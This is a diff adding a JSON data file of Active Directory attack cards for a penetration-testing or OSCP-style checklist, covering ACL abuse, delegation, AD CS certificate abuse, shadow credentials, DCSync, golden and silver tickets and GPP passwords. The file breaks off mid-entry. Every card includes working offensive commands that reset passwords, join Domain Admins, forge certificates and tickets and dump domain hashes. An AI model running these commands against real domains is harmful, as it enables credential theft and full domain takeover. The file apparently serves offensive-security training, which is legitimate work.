@@ -1,0 +1,2093 @@
+[
+ {
+  "id": "v3-ad-10",
+  "phase": "AD Set: Domain Escalation",
+  "title": "ACL abuse (GenericAll, GenericWrite, WriteDACL)",
+  "description": "BloodHound reveals ACL misconfigs. GenericAll on a user = reset their password. On a group = add yourself. WriteDACL = grant yourself any permissions.",
+  "commands": [
+   {
+    "cmd": "net rpc password 'targetuser' 'NewPassword123!' -U 'domain.local/compromised%password' -S $DC_IP",
+    "explanation": "GenericAll or ForceChangePassword on a USER: reset their password over SAMR without knowing the old one. 'targetuser' and 'compromised' are placeholders — fill in the names from the edge"
+   },
+   {
+    "cmd": "net rpc group addmem 'Domain Admins' 'compromised' -U 'domain.local/compromised%password' -S $DC_IP",
+    "explanation": "GenericAll or GenericWrite on a GROUP: add your own principal to it. Any group works, not just Domain Admins — substitute the group from the edge"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "bloodyAD",
+    "url": "https://github.com/CravateRouge/bloodyAD"
+   },
+   {
+    "label": "PowerSploit / PowerUp",
+    "url": "https://github.com/PowerShellMafia/PowerSploit"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "BloodHound CE",
+    "url": "https://github.com/SpecterOps/BloodHound"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Abusing AD-DACL: GenericAll",
+    "url": "https://www.hackingarticles.in/genericall-active-directory-abuse/"
+   },
+   {
+    "label": "Abusing AD-DACL: WriteDacl",
+    "url": "https://www.hackingarticles.in/abusing-ad-dacl-writedacl/"
+   },
+   {
+    "label": "DACL Abuse (The Hacker Recipes)",
+    "url": "https://thehacker.recipes/ad/movement/dacl/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn a specific ACL edge that BloodHound drew into either a credential you control or membership of a group you want, using the one abuse that matches that edge.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated domain credential to act as the source principal",
+    "need": "cred"
+   },
+   {
+    "text": "BloodHound collected and the outbound edge identified from your owned principal — without that edge none of these commands will be permitted",
+    "need": "domain"
+   },
+   {
+    "text": "DC reachable for LDAP/SAMR; these all talk to the domain, so $DC_IP is the right target",
+    "need": "dc"
+   }
+  ],
+  "expected": "net rpc password returns silently with exit status 0 on success, and prints NT_STATUS_ACCESS_DENIED when the right is not actually there. net rpc group addmem is likewise silent on success. dacledit prints a DACL modification summary naming the principal, the target and the right written. targetedKerberoast prints a $krb5tgs$ hash per account it manages to SPN.",
+  "interpretation": "The edge decides the command — there is no generic ACL attack, so read the edge type before you type anything. GenericAll on a user means reset the password; GenericAll or GenericWrite on a group means add a member; WriteDACL means grant yourself a right first and then abuse it; GenericWrite on a user means the SPN-then-Kerberoast route. Running the wrong one produces NT_STATUS_ACCESS_DENIED and tells you nothing about the real path. ACCESS_DENIED is the single most common result here and it usually means one of three things: the edge is inherited from a group you are not actually in, the edge points at an object you misread in the graph, or the effective ACE is on the OU rather than the object. Re-read the BloodHound path, including the group memberships in the middle of it, before blaming the tool. Resetting a password is destructive and loud: it breaks whatever service or user was using that account, it is visible to the box owner, and on a shared lab it is rude. Where you have a choice, prefer the group-membership or SPN routes, which are reversible, and write down the original state. Group membership changes are not instant everywhere — a Kerberos ticket you already hold does not contain the new group SID, so request a fresh TGT (log out and back in, or get a new ticket) before concluding the membership did not take. Finally, adding yourself to Domain Admins is the obvious move and also the one most likely to be noticed; if a smaller group gets you the same host, use it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The ACL abuse succeeded — password reset, group joined, or SPN hash obtained. Verify with an authentication attempt, then move on to what the new access buys"
+   },
+   {
+    "set": "done_none",
+    "when": "Commands ran, authentication worked, and the server refused the modification — the edge is not exploitable from this principal. That is a complete answer, record it and take another BloodHound path"
+   },
+   {
+    "set": "review",
+    "when": "The write appeared to succeed but the new access does not work — request a fresh Kerberos ticket and re-test before deciding it failed"
+   },
+   {
+    "set": "blocked",
+    "when": "No BloodHound data to pick an edge from, or LDAP/SAMR will not bind at all — go back to domain enumeration first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-dacledit -action write -rights FullControl -principal compromised -target targetuser domain.local/compromised:password",
+    "explanation": "WriteDACL on an object: write yourself a FullControl ACE first, then come back and use the abuse the new right unlocks (password reset, group write, or DCSync on the domain object)",
+    "note": "Two-stage attack: this only grants the right, it does not use it. Resolve domain.local in DNS or /etc/hosts, or add -dc-ip, or the LDAP bind will fail. Record what you changed — -action remove reverts it."
+   },
+   {
+    "cmd": "python3 targetedKerberoast.py -d domain.local -u compromised -p password --dc-ip $DC_IP",
+    "explanation": "GenericWrite on a user: write an SPN onto the account, Kerberoast it, then delete the SPN again. Use this when you must not change the target's password",
+    "note": "targetedKerberoast.py is not installed. Only worth it if the account's password is human-chosen and crackable; a long or random password makes the hash useless."
+   }
+  ],
+  "conditional": {
+   "when": "BloodHound (or a DACL read) shows an outbound GenericAll, GenericWrite, WriteDACL or WriteOwner edge from a principal you control to a user, group or computer"
+  },
+  "install": "targetedKerberoast.py is not in Kali — clone it from https://github.com/ShutdownRepo/targetedKerberoast. net, rpcclient and impacket-dacledit are already installed.",
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-11",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Constrained & unconstrained delegation",
+  "description": "Delegation allows services to impersonate users. Constrained = impersonate any user to specific services. Unconstrained = stores TGTs in memory.",
+  "commands": [
+   {
+    "cmd": "impacket-findDelegation domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Enumerate every account with delegation configured. Run this first — it is cheap, read-only and tells you whether this whole card applies"
+   },
+   {
+    "cmd": "impacket-getST -spn cifs/dc.domain.local -impersonate Administrator domain.local/svc_account:password -dc-ip $DC_IP",
+    "explanation": "Constrained delegation: ask the KDC for a ticket to the named SPN while impersonating Administrator, via S4U2Self plus S4U2Proxy. cifs/dc.domain.local and svc_account are placeholders — use the SPN and account findDelegation reported"
+   },
+   {
+    "cmd": "export KRB5CCNAME=Administrator.ccache",
+    "explanation": "Point impacket at the ticket getST just wrote. The filename must match the .ccache actually on disk"
+   },
+   {
+    "cmd": "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
+    "explanation": "Use the impersonated ticket against the host whose SPN you requested. The hostname must be the FQDN that appears in the SPN, not an IP"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PKINITtools",
+    "url": "https://github.com/dirkjanm/PKINITtools"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Domain Escalation: Unconstrained Deleg.",
+    "url": "https://www.hackingarticles.in/domain-escalation-unconstrained-delegation/"
+   },
+   {
+    "label": "Kerberos Constrained Delegation",
+    "url": "https://www.hackingarticles.in/kerberos-constrained-delegation-exploitation/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether any account in the domain is trusted for delegation, and if you hold one, use it to mint a service ticket as an administrator.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated domain credential for the enumeration step",
+    "need": "cred"
+   },
+   {
+    "text": "For the attack steps, the password or NT hash of the delegating account itself",
+    "need": "cred"
+   },
+   {
+    "text": "Time synced with the DC and the DC's FQDN resolvable — Kerberos fails on clock skew and on names it cannot resolve",
+    "need": "dc"
+   }
+  ],
+  "expected": "findDelegation prints a table of AccountName, AccountType, DelegationType and DelegationRightsTo — the DelegationType column reads 'Unconstrained', 'Constrained' or 'Constrained w/ Protocol Transition'. getST writes a file named after the impersonated user, printing 'Saving ticket in Administrator.ccache'. psexec with -k -no-pass lands a SYSTEM shell showing 'nt authority\\system'.",
+  "interpretation": "A delegation flag is an indicator to investigate, never proof of anything. findDelegation reads attributes over LDAP, so it reports what is configured; exploiting it needs the delegating account's own credential, which you usually do not have at this point. If findDelegation lists accounts but you hold none of them, this card is a lead for later, not a step you can finish now. The two delegation types are attacked completely differently. Constrained delegation is the one these commands cover: you authenticate as the delegating service account and the KDC hands you a ticket to a specific, pre-authorised SPN. Unconstrained delegation is not exploited this way at all — it needs you to coerce a privileged account into authenticating to the unconstrained host so its TGT lands in that host's memory, which means you need code execution on that host plus a coercion primitive, and that is a different card. Three failure modes burn time. Without protocol transition (TRUSTED_TO_AUTH_FOR_DELEGATION unset) S4U2Self will not give you a forwardable ticket, so getST fails with a KDC error even though the account is listed as constrained. Accounts marked sensitive, flagged 'not delegated', or in Protected Users cannot be impersonated at all — Administrator is frequently in exactly that state, so if it refuses, try a different privileged user rather than assuming the technique is broken. And the SPN is literal: a ticket for cifs/host gets you SMB only, so psexec works while an LDAP or MSSQL action does not. KRB_AP_ERR_SKEW means fix your clock, not the attack.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Ticket obtained and it authenticates to the target service — carry the shell or the dumped hashes forward"
+   },
+   {
+    "set": "done_none",
+    "when": "findDelegation ran cleanly and reported no delegation anywhere in the domain — complete, there is no delegation path here"
+   },
+   {
+    "set": "review",
+    "when": "Delegation accounts exist but you hold none of their credentials, or the impersonated user is protected — park it and revisit when you own one of those accounts"
+   },
+   {
+    "set": "blocked",
+    "when": "Kerberos errors on clock skew or name resolution, or LDAP will not bind — fix time sync and /etc/hosts before anything else"
+   }
+  ],
+  "conditional": {
+   "when": "findDelegation reports an account with constrained or unconstrained delegation AND you hold that account's password or hash — the flag alone is only an indicator"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-12",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD CS (Certificate Services) abuse",
+  "description": "Misconfigured certificate templates (ESC1-ESC8) allow domain escalation. Certipy automates finding and exploiting these. Increasingly common on OSCP.",
+  "commands": [
+   {
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+    "explanation": "Enumerate the CA and its templates and show only the ones certipy judges abusable. This is the read-only step that decides whether the rest of the card applies"
+   },
+   {
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-NAME' -template 'VulnTemplate' -upn 'administrator@domain.local'",
+    "explanation": "Request a certificate from the template, supplying the administrator's UPN in the Subject Alternative Name. CA-NAME and VulnTemplate are placeholders — copy the exact strings out of the find output"
+   },
+   {
+    "cmd": "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP",
+    "explanation": "Authenticate to the DC with the resulting .pfx over PKINIT and read back the NT hash of the account you impersonated"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Certipy",
+    "url": "https://github.com/ly4k/Certipy"
+   },
+   {
+    "label": "Certify",
+    "url": "https://github.com/GhostPack/Certify"
+   },
+   {
+    "label": "PKINITtools",
+    "url": "https://github.com/dirkjanm/PKINITtools"
+   }
+  ],
+  "guides": [
+   {
+    "label": "ADCS Exploitation: Common Attacks",
+    "url": "https://medium.com/@offsecdeer/adcs-exploitation-part-1-common-attacks-b7ae62519828"
+   },
+   {
+    "label": "AD CS Certificate Templates",
+    "url": "https://thehacker.recipes/ad/movement/adcs/certificate-templates"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether this domain runs a certificate authority with a template you can enrol in that lets you ask for a certificate as somebody else.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Any validated domain credential; low-privileged is enough to enumerate templates",
+    "need": "cred"
+   },
+   {
+    "text": "A CA found in the domain, from certipy find itself or from the nxc ldap adcs module",
+    "need": "domain"
+   },
+   {
+    "text": "certipy installed (see install note) and the DC reachable over LDAP",
+    "need": "dc"
+   }
+  ],
+  "expected": "certipy find with -vulnerable -stdout prints a Certificate Authorities block followed by Certificate Templates, each vulnerable one carrying a [!] Vulnerabilities line naming an ESC number and the reason. req prints 'Successfully requested certificate' and saves administrator.pfx. auth prints the UPN it authenticated as and a line 'Got hash for administrator@domain.local: aad3b4...:<nthash>'.",
+  "interpretation": "Which attack you run is decided entirely by what find reports, so do not pick an ESC number in advance. The command here is the ESC1 shape — a template that lets the enrollee supply the Subject Alternative Name, permits client authentication, and does not require manager approval or authorised signatures. If find names ESC2, ESC3, ESC4, ESC6, ESC8 or something else, the follow-up command is different and lives on the ESC deep-dive card. If find reports no vulnerable templates, that is a complete and useful result: AD CS is present but not misconfigured, and you should stop here rather than firing requests at every template. Read find's output literally. Template and CA names contain spaces and exact casing, and a mistyped name fails with a template-not-found error that looks like the attack failed. Several things can make a correct-looking ESC1 fail: the CA may not have the template enabled even though it exists, enrollment rights may come from a group you are not in, and on patched CAs the 2022 strong-mapping change means a certificate with only a UPN may authenticate but map to nothing useful, which shows up as a KDC_ERR_CLIENT_NAME_MISMATCH at the auth step rather than at request time. The hash you get back is an NT hash, so the next move is pass-the-hash or DCSync, not a password. Certificates survive a password change, which is why this path is worth more than a cracked password, but it also means you are leaving a durable credential behind — note the certificate you issued.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A vulnerable template exploited and a privileged NT hash or a working certificate in hand — go to DCSync or pass-the-hash"
+   },
+   {
+    "set": "done_none",
+    "when": "certipy find ran, enumerated the CA and reported nothing vulnerable — AD CS offers no path, this check is COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "A template is flagged vulnerable but the request or the PKINIT auth fails — check template and CA names, enrollment rights and the strong-mapping behaviour before writing it off"
+   },
+   {
+    "set": "na",
+    "when": "No Enrollment Services object and no CA in the domain — AD CS is not deployed, this card does not apply"
+   }
+  ],
+  "conditional": {
+   "when": "AD CS is actually deployed in the domain — an Enrollment Services object exists in the configuration partition — and certipy find reports at least one template as vulnerable"
+  },
+  "scope": "domain",
+  "seeAlso": [
+   {
+    "id": "v3-adx-10",
+    "title": "ADCS ESC1-ESC8 deep dive",
+    "why": "the ESC-by-ESC deep dive"
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-13",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Shadow Credentials",
+  "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
+  "commands": [
+   {
+    "cmd": "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP",
+    "explanation": "certipy does the whole chain: writes a key credential onto the target, authenticates with it over PKINIT, reads back the NT hash, then removes what it added. 'targetcomputer$' is a placeholder — note the trailing dollar for a computer account"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pywhisker",
+    "url": "https://github.com/ShutdownRepo/pywhisker"
+   },
+   {
+    "label": "Whisker",
+    "url": "https://github.com/eladshamir/Whisker"
+   },
+   {
+    "label": "PKINITtools",
+    "url": "https://github.com/dirkjanm/PKINITtools"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Shadow Credentials (ired.team)",
+    "url": "https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/shadow-credentials"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use write access over a target's msDS-KeyCredentialLink to authenticate as that account without touching its password.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated credential for the principal that holds the write right",
+    "need": "cred"
+   },
+   {
+    "text": "A BloodHound edge or DACL read showing write access to the target's msDS-KeyCredentialLink or full control over the object",
+    "need": "domain"
+   },
+   {
+    "text": "PKINIT available: the DC must hold a certificate, so this needs AD CS in the domain",
+    "need": "dc"
+   },
+   {
+    "text": "certipy or pywhisker installed — neither certipy under that name nor pywhisker is here by default"
+   }
+  ],
+  "expected": "certipy shadow auto prints a sequence: saving the certificate, authenticating as the target, then 'Got hash for targetcomputer$@domain.local: aad3b4...:<nthash>', and finally that it restored the original msDS-KeyCredentialLink value. pywhisker --action add prints the generated device ID and the path and password of the .pfx it wrote.",
+  "interpretation": "This is the quiet alternative to a password reset: you never change the target's password, so nothing breaks for its legitimate user or service, and the access is reversible. That makes it the preferred ACL abuse when you have the choice. The hard precondition is PKINIT, and it is the thing that most often makes this fail in a lab that has no certificate authority. If the domain has no AD CS, the DC has no certificate, PKINIT is unavailable, and the write will succeed while the authentication step fails — read that as 'no PKINIT', not as 'the write right was wrong'. certipy's error at that point mentions the KDC having no certificate or the PKINIT exchange failing, which is a different error from an LDAP access denied. Know what the hash buys you. For a computer account, the NT hash lets you ask for tickets as that machine, which is useful for RBCD and for silver tickets to its own services, but it is not a shell on that host. For a user account the hash is straightforwardly reusable with pass-the-hash. Access denied on the write means the edge is not what you thought — re-read the BloodHound path including intermediate group memberships. And the attribute is multi-valued, so an existing Windows Hello entry does not block you; equally, your entry stays until something removes it, which is why the auto mode's restore step and the pywhisker remove command matter.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "NT hash or a usable certificate obtained for the target account, and the attribute restored — move on to pass-the-hash, RBCD or Kerberos auth as that account"
+   },
+   {
+    "set": "done_none",
+    "when": "You hold the write right and the attack ran, but the account's access gets you nothing new — complete, nothing of value here"
+   },
+   {
+    "set": "review",
+    "when": "The write succeeded and the PKINIT authentication failed — almost certainly no DC certificate, confirm whether AD CS exists before retrying"
+   },
+   {
+    "set": "blocked",
+    "when": "Access denied writing the attribute, or no tool installed — recheck the ACL edge, or install certipy-ad / pywhisker"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 pywhisker.py -d domain.local -u compromised -p password --target targetuser --action add --dc-ip $DC_IP",
+    "explanation": "pywhisker route when you want the steps separate: this adds the key credential and writes out a certificate plus its password, which you then use with a PKINIT tool to get a TGT",
+    "note": "pywhisker is not installed. It only adds the credential — getting the hash or a ticket from the certificate is a separate step with PKINITtools."
+   },
+   {
+    "cmd": "python3 pywhisker.py -d domain.local -u compromised -p password --target targetuser --action remove --device-id <ID> --dc-ip $DC_IP",
+    "explanation": "Cleanup for the pywhisker route: remove the key credential you added. <ID> is the device ID pywhisker printed when it added it",
+    "note": "Do this. The attribute is multi-valued and real deployments use it for Windows Hello, so leaving your entry behind is a visible change to the domain."
+   }
+  ],
+  "conditional": {
+   "when": "you hold GenericAll or GenericWrite over the target object AND the domain has a KDC capable of PKINIT — in practice a DC with a domain controller certificate, which means AD CS is deployed"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-14",
+  "phase": "AD Set: Domain Escalation",
+  "title": "DCSync — dump all domain hashes",
+  "description": "With DA, Enterprise Admin, or DS-Replication-Get-Changes-All, you can DCSync to extract every account's NTLM hash from the DC.",
+  "commands": [
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "The whole job: replicate NTDS and also dump the DC's local SAM, LSA secrets and cached credentials. $IP must be the DC here — DCSync is a request to a domain controller, not to any host"
+   },
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP -just-dc-user Administrator",
+    "explanation": "Pull one account instead of the whole database. Use this when the domain is large or you only need Administrator or krbtgt"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Credential Dumping: DCSync",
+    "url": "https://www.hackingarticles.in/credential-dumping-dcsync-attack/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Replicate the entire NTDS database off the domain controller so that every account's NT hash, krbtgt included, is in your hands.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A credential or NT hash for an account with replication rights",
+    "need": "cred"
+   },
+   {
+    "text": "The domain controller reachable — these commands must target the DC, so set $IP to the DC (or use the $DC_IP form)",
+    "need": "dc"
+   },
+   {
+    "text": "Domain name known and resolvable",
+    "need": "domain"
+   }
+  ],
+  "expected": "Lines in the form domain\\user:RID:lmhash:nthash::: — thousands of them on a real domain. Before the user rows you get [*] Target system bootKey, then the local SAM hashes, LSA secrets including any service account cleartexts, and finally '[*] Dumping Domain Credentials (domain\\uid:rid:lmhash:nthash)' followed by the NTDS contents. krbtgt appears as one of those rows.",
+  "interpretation": "This is the end of the AD set, so treat the output as evidence and save it to a file rather than scrolling past it. The two rows that matter most are Administrator, which gets you a shell on everything, and krbtgt, which is the golden-ticket key. Everything else is credential reuse material for the standalone boxes and for any host you have not yet taken. Get the target right. DCSync is a DRSUAPI replication request and only a domain controller will answer it, so pointing these commands at a member server returns an RPC error that looks like a rights problem but is not. The commands here use $IP, which means you must have the DC selected as the current target; the nxc alternative uses $DC_IP and is therefore harder to get wrong. Read failures precisely. STATUS_ACCESS_DENIED at the DRSUAPI stage means the account lacks replication rights — that is a real answer about the account, not a broken command, and the fix is to find the right account rather than to retry with another tool. An RPC bind failure or a connection reset is a reachability or SMB problem instead. Note also that without -just-dc this command dumps the DC's local SAM and LSA as well, which is slower but frequently hands you a service account password in cleartext from LSA secrets, so do not filter that part out. The hashes are NT hashes: use them with pass-the-hash directly, and only bother cracking the ones you need in plaintext for the report.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "NTDS dumped and saved — the domain is compromised. Record Administrator and krbtgt, then go capture proof on every machine in the set"
+   },
+   {
+    "set": "done_none",
+    "when": "The command ran against the DC and the account was refused replication rights — a definite answer about this account, go find one that has them"
+   },
+   {
+    "set": "review",
+    "when": "Partial output, or it errored part way through — rerun with -just-dc-user against a single account to confirm whether the right exists at all"
+   },
+   {
+    "set": "blocked",
+    "when": "RPC will not bind, or you are pointed at a member server instead of the DC — fix the target and SMB reachability first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-secretsdump domain.local/user@$IP -hashes :'<NTLM_HASH>'",
+    "explanation": "Same DCSync driven by an NT hash instead of a password — note the leading colon, which leaves the LM half empty",
+    "note": "Replace <NTLM_HASH> with the NT half only. The leading colon is required."
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local --ntds",
+    "explanation": "NetExec equivalent, handy because it already points at $DC_IP and formats the output for cracking",
+    "note": "Needs the same replication rights. nxc will say it is dumping NTDS and then refuse if the account lacks them."
+   }
+  ],
+  "conditional": {
+   "when": "you hold an account with the DS-Replication-Get-Changes and Get-Changes-All rights — Domain Admins, Enterprise Admins, the DC's own machine account, or a user handed the right by an ACL"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-15",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Golden & Silver Tickets",
+  "description": "Golden ticket = forge any TGT using krbtgt hash (full domain access). Silver ticket = forge TGS for specific service. Useful for persistence if you lose access.",
+  "commands": [
+   {
+    "cmd": "impacket-lookupsid domain.local/user:password@$IP",
+    "explanation": "Get the domain SID first — ticketer needs it and will not guess it. The SID is the long S-1-5-21-... prefix shared by every account it prints"
+   },
+   {
+    "cmd": "impacket-ticketer -nthash <KRBTGT_HASH> -domain-sid <DOMAIN_SID> -domain domain.local Administrator",
+    "explanation": "Forge a TGT for Administrator signed with the krbtgt hash. Writes Administrator.ccache in the current directory"
+   },
+   {
+    "cmd": "export KRB5CCNAME=Administrator.ccache",
+    "explanation": "Point impacket at the forged ticket. The filename must match the .ccache that was actually written"
+   },
+   {
+    "cmd": "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
+    "explanation": "Use the ticket for a shell on the DC. The hostname has to be the FQDN, because Kerberos authenticates to a name, not an address"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "Rubeus",
+    "url": "https://github.com/GhostPack/Rubeus"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Domain Persistence: Golden Ticket",
+    "url": "https://www.hackingarticles.in/domain-persistence-golden-ticket-attack/"
+   },
+   {
+    "label": "Domain Persistence: Silver Ticket",
+    "url": "https://www.hackingarticles.in/domain-persistence-silver-ticket-attack/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Forge a Kerberos ticket from a stolen key — krbtgt for domain-wide access, a service account hash for one service — so that access survives a password change.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "krbtgt or a service account NT hash already in hand, normally from DCSync",
+    "need": "cred"
+   },
+   {
+    "text": "The domain SID",
+    "need": "domain"
+   },
+   {
+    "text": "The DC's FQDN resolvable and your clock synced to the DC — a forged ticket still has to pass time and name checks",
+    "need": "dc"
+   }
+  ],
+  "expected": "lookupsid prints 'Domain SID is: S-1-5-21-...' followed by the RID list. ticketer prints that it is creating the ticket, adding the standard group RIDs, and then 'Saving ticket in Administrator.ccache'. psexec with -k -no-pass returns a SYSTEM shell; whoami shows nt authority\\system.",
+  "interpretation": "On the OSCP this is a persistence and robustness tool, not the way in. If you have the krbtgt hash you already own the domain, and the shorter route to a shell is pass-the-hash with the Administrator hash. The reason to forge anyway is that a golden ticket keeps working if the Administrator password is rotated, and that a silver ticket touches no DC at all. Forged tickets fail for boring reasons. The ticket is valid only for the domain SID you put in it, so a wrong or partial SID produces a ticket the DC rejects outright. Kerberos is name-based: authenticate to dc.domain.local, not to an IP, and make sure that name resolves to the right host via /etc/hosts, or you will get a principal-unknown error. Clock skew beyond five minutes gives KRB_AP_ERR_SKEW, so sync time with the DC before blaming the forgery. And KRB5CCNAME must point at the file that actually exists — a mismatch between the exported name and the written filename silently falls back to password authentication, which then fails with -no-pass. Know the difference between the two tickets. A golden ticket is a TGT, so it works for any service in the domain and must be presented to the DC. A silver ticket is a service ticket for one SPN, so it is narrow but needs nothing from the DC, which makes it the one to reach for when the DC is watched or when all you have is a computer account hash. Either way, these are forged credentials in a shared environment: note what you created, and in the report state plainly that access was obtained with a forged ticket.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Forged ticket accepted and a shell or service access obtained — record how you got it for the report"
+   },
+   {
+    "set": "done_none",
+    "when": "Not needed: you already have working administrative access by hash or password, so no ticket forging is required — a complete, correct outcome"
+   },
+   {
+    "set": "review",
+    "when": "Ticket created but rejected — recheck the domain SID, the FQDN, clock skew and KRB5CCNAME in that order"
+   },
+   {
+    "set": "blocked",
+    "when": "No krbtgt or service hash, or no domain SID — go back to DCSync or an LSA dump first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-ticketer -nthash <SERVICE_NTLM> -domain-sid <DOMAIN_SID> -domain domain.local -spn CIFS/target.domain.local Administrator",
+    "explanation": "Silver ticket instead: forge a service ticket for one SPN on one host, signed with that service account's or computer account's hash. No DC involvement at ticket-use time",
+    "note": "Scope is exactly the SPN you name — CIFS gets you SMB on that host and nothing else. Needs the service's own NT hash, which for a computer account you get from DCSync or an LSA dump."
+   }
+  ],
+  "conditional": {
+   "when": "you already hold the krbtgt NT hash (golden) or a service account's NT hash (silver) plus the domain SID. Without one of those hashes there is nothing to forge, so this card comes after DCSync, not before"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-ad-15a",
+  "phase": "AD Set: Domain Escalation",
+  "title": "GPP / cPassword (Group Policy Preferences)",
+  "description": "Old GPP stored encrypted passwords in SYSVOL readable by all domain users. Microsoft published the AES key — any domain user can decrypt them.",
+  "commands": [
+   {
+    "cmd": "nxc smb $DC_IP -u 'user' -p 'password' -M gpp_password",
+    "explanation": "NetExec's gpp_password module walks SYSVOL, finds cPassword in the policy XML and decrypts it in one pass. Cheapest first move"
+   },
+   {
+    "cmd": "impacket-Get-GPPPassword domain.local/user:password@$IP",
+    "explanation": "Impacket's equivalent, which also decrypts automatically. Worth running as a second opinion because the two tools look in slightly different places"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this domain still carries a Group Policy Preferences cPassword in SYSVOL, which any domain user can read and decrypt to cleartext.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Any validated domain credential — read access to SYSVOL is all this needs",
+    "need": "cred"
+   },
+   {
